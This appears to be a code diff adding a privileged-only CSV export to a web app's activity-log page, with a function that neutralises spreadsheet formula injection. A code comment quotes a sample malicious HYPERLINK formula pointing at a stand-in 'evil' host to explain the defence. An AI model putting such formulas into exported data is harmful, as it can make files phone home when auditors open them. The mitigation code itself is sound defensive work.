@@ -44,8 +44,10 @@ import {
   Trash2,
   Search as SearchIcon,
   Filter as FilterIcon,
+  Download,
   X,
 } from "lucide-react";
+import { useToast } from "@/hooks/use-toast";
 
 type DateRangeKey = "today" | "7d" | "30d" | "all" | "custom";
 
@@ -156,6 +158,63 @@ function parseLocalDateInput(value: string): Date | null {
   const [y, m, d] = value.split("-").map(Number);
   if (!y || !m || !d) return null;
   return new Date(y, m - 1, d, 0, 0, 0, 0);
+}
+
+/**
+ * Neutralise CSV/Excel formula injection.
+ *
+ * If a cell starts (after optional whitespace) with one of the formula
+ * trigger characters that Excel/Sheets/LibreOffice will evaluate, prefix
+ * it with a single quote so the value is rendered literally instead of
+ * being executed as a formula. This is the OWASP-recommended mitigation
+ * for compliance/audit CSV exports — without it, a logged summary like
+ * `=HYPERLINK("https://evil","click")` would phone home when an auditor
+ * opens the file.
+ *
+ * Trigger set covers `= + - @` plus the less-known tab and CR variants.
+ */
+function neutralizeFormula(value: string): string {
+  if (value.length === 0) return value;
+  if (/^[\s]*[=+\-@\t\r]/.test(value)) return `'${value}`;
+  return value;
+}
+
+function csvField(v: unknown): string {
+  if (v === null || v === undefined) return "";
+  const safe = neutralizeFormula(String(v));
+  // RFC 4180: any field containing a quote, comma, CR, or LF must be
+  // double-quoted, and embedded quotes are doubled.
+  if (/[",\r\n]/.test(safe)) return `"${safe.replace(/"/g, '""')}"`;
+  return safe;
+}
+
+/**
+ * Build the CSV body for the activity export. Pure, side-effect free —
+ * easy to reason about and trivial to unit-test.
+ *
+ * Header row is emitted verbatim — callers MUST pass trusted static
+ * literals (e.g. column names defined in code). Data fields are passed
+ * through `csvField` for both formula neutralisation and RFC 4180 quoting.
+ * The result is prefixed with a UTF-8 BOM (so Excel detects the encoding)
+ * and uses CRLF line endings (the RFC 4180 default).
+ */
+export function serializeActivityCsv(headers: string[], items: ActivityItem[]): string {
+  const lines = [
+    headers.join(","),
+    ...items.map((i) =>
+      [
+        i.createdAt,
+        i.actorName,
+        i.action,
+        i.entityType ?? "",
+        i.entityId ?? "",
+        i.summary ?? "",
+      ]
+        .map(csvField)
+        .join(","),
+    ),
+  ];
+  return "\uFEFF" + lines.join("\r\n") + "\r\n";
 }
 
 function entityHref(item: ActivityItem): string | null {
@@ -299,6 +358,32 @@ export default function Activity() {
       ? actionLabel(actionFilter[0])
       : `${actionFilter.length} actions`;
 
+  const { toast } = useToast();
+  const canExport = isPrivileged;
+  // CSV is built client-side from the same `filtered` view the user sees on
+  // screen, so every active filter (search, date, action, entity, actor) is
+  // honoured naturally — the canonical "what auditors are looking at right
+  // now" snapshot. If older events haven't been loaded yet we surface a
+  // tooltip so the operator knows to "Load older events" first.
+  const handleExportCsv = () => {
+    if (filtered.length === 0) return;
+    const headers = ["timestamp", "actor", "action", "entity_type", "entity_id", "summary"];
+    const csv = serializeActivityCsv(headers, filtered);
+    const blob = new Blob([csv], { type: "text/csv;charset=utf-8" });
+    const url = URL.createObjectURL(blob);
+    const a = document.createElement("a");
+    a.href = url;
+    a.download = `activity-log-${format(new Date(), "yyyy-MM-dd-HHmm")}.csv`;
+    document.body.appendChild(a);
+    a.click();
+    document.body.removeChild(a);
+    URL.revokeObjectURL(url);
+    toast({
+      title: "Activity log exported",
+      description: `${filtered.length} event${filtered.length === 1 ? "" : "s"} written to CSV.`,
+    });
+  };
+
   return (
     <div className="space-y-6">
       <div className="flex flex-col sm:flex-row sm:items-end justify-between gap-4">
@@ -310,6 +395,35 @@ export default function Activity() {
               : "Your recent actions across the portal."}
           </p>
         </div>
+        {canExport && (
+          <TooltipProvider delayDuration={200}>
+            <Tooltip>
+              <TooltipTrigger asChild>
+                {/* span wrapper so the tooltip still fires when the button is disabled */}
+                <span className="inline-flex">
+                  <Button
+                    variant="outline"
+                    size="sm"
+                    onClick={handleExportCsv}
+                    disabled={isLoading || filtered.length === 0}
+                    data-testid="activity-export-csv"
+                    aria-label="Export activity log to CSV"
+                  >
+                    <Download className="h-4 w-4 mr-2" />
+                    Export CSV
+                  </Button>
+                </span>
+              </TooltipTrigger>
+              <TooltipContent side="bottom">
+                {filtered.length === 0
+                  ? "Nothing to export with the current filters."
+                  : hasNextPage
+                  ? `Exports the ${filtered.length} event${filtered.length === 1 ? "" : "s"} currently shown. Load older events first to include them.`
+                  : `Exports the ${filtered.length} event${filtered.length === 1 ? "" : "s"} matching your filters.`}
+              </TooltipContent>
+            </Tooltip>
+          </TooltipProvider>
+        )}
       </div>
 
       <Card>
